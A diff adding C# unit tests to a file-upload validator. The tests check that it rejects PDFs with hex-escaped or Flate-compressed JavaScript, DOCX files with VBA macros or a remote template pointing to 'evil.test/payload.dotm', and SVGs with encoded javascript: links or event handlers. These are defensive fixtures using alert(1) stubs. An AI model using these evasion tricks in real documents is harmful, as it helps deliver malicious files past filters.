@@ -607,4 +607,109 @@ public sealed class FileGuardValidationTests : IDisposable
         Assert.Equal(StatusCodes.Status400BadRequest, httpContext.Response.StatusCode);
     }
 
+    // =========================================================================
+    // 10. PROTECTIONS RENFORCÉES (PDF HEX/FLATE, OFFICE MACROS/RELS, SVG, JSON)
+    // =========================================================================
+
+    [Fact]
+    public void ValidateWithPolicy_PdfWithHexEscapedJs_ReturnsDangerousContentDetected()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Pdf)
+            .Build();
+
+        var pdf = TestFileFactory.CreateFromText("hex.pdf", "%PDF-1.7\n1 0 obj << /J#53 (app.alert(1)) >> endobj\n%%EOF");
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, pdf.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_PdfWithFlateCompressedJs_ReturnsDangerousContentDetected()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Pdf)
+            .Build();
+
+        using var compressed = new MemoryStream();
+        using (var zlib = new System.IO.Compression.ZLibStream(compressed, System.IO.Compression.CompressionLevel.Fastest, leaveOpen: true))
+        {
+            zlib.Write("1 0 obj << /OpenAction << /S /JavaScript /JS (alert(1)) >> >> endobj"u8);
+        }
+
+        byte[] header = "%PDF-1.7\n1 0 obj << /Filter /FlateDecode >>\nstream\n"u8.ToArray();
+        byte[] footer = "\nendstream\nendobj\n%%EOF"u8.ToArray();
+        byte[] fullPdf = [.. header, .. compressed.ToArray(), .. footer];
+
+        var pdf = TestFileFactory.CreateFromBytes("compressed.pdf", fullPdf);
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, pdf.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_DocxWithVbaMacro_ReturnsDangerousContentDetected()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Docx)
+            .Build();
+
+        var docx = TestFileFactory.CreateZipArchive("macro.docx",
+            ("[Content_Types].xml", "<Types/>"u8.ToArray()),
+            ("word/document.xml", "<w:document/>"u8.ToArray()),
+            ("word/vbaProject.bin", "MZ_FAKE_VBA"u8.ToArray()));
+
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, docx.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_DocxWithExternalTemplateRelationship_ReturnsDangerousContentDetected()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Docx)
+            .Build();
+
+        var docx = TestFileFactory.CreateZipArchive("template_injection.docx",
+            ("[Content_Types].xml", "<Types/>"u8.ToArray()),
+            ("word/document.xml", "<w:document/>"u8.ToArray()),
+            ("word/_rels/settings.xml.rels", "<Relationships><Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate\" Target=\"https://evil.test/payload.dotm\" TargetMode=\"External\"/></Relationships>"u8.ToArray()));
+
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, docx.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_DocxWithBenignExternalHyperlink_ReturnsValid()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Docx)
+            .Build();
+
+        var docx = TestFileFactory.CreateZipArchive("hyperlink.docx",
+            ("[Content_Types].xml", "<Types/>"u8.ToArray()),
+            ("word/document.xml", "<w:document/>"u8.ToArray()),
+            ("word/_rels/document.xml.rels", "<Relationships><Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink\" Target=\"https://example.com\" TargetMode=\"External\"/></Relationships>"u8.ToArray()));
+
+        Assert.Equal(FileValidationStatus.Valid, docx.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_SvgWithEncodedEntityAndDomEvent_ReturnsDangerousContentDetected()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowImages(ImageFormat.Svg)
+            .Build();
+
+        var svgEncoded = TestFileFactory.CreateFromText("encoded.svg", "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"java&#x73;cript:alert(1)\">x</a></svg>");
+        var svgEvent = TestFileFactory.CreateFromText("event.svg", "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect onanimationstart=\"alert(1)\"/></svg>");
+
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, svgEncoded.ValidateWithPolicy(policy));
+        Assert.Equal(FileValidationStatus.DangerousContentDetected, svgEvent.ValidateWithPolicy(policy));
+    }
+
+    [Fact]
+    public void ValidateWithPolicy_MalformedJson_ReturnsInvalidContentStructure()
+    {
+        var policy = FileValidationPolicy.Create()
+            .AllowDocuments(DocumentFormat.Json)
+            .Build();
+
+        var badJson = TestFileFactory.CreateFromText("bad.json", "{ \"key\": invalid }");
+        Assert.Equal(FileValidationStatus.InvalidContentStructure, badJson.ValidateWithPolicy(policy));
+    }
 }
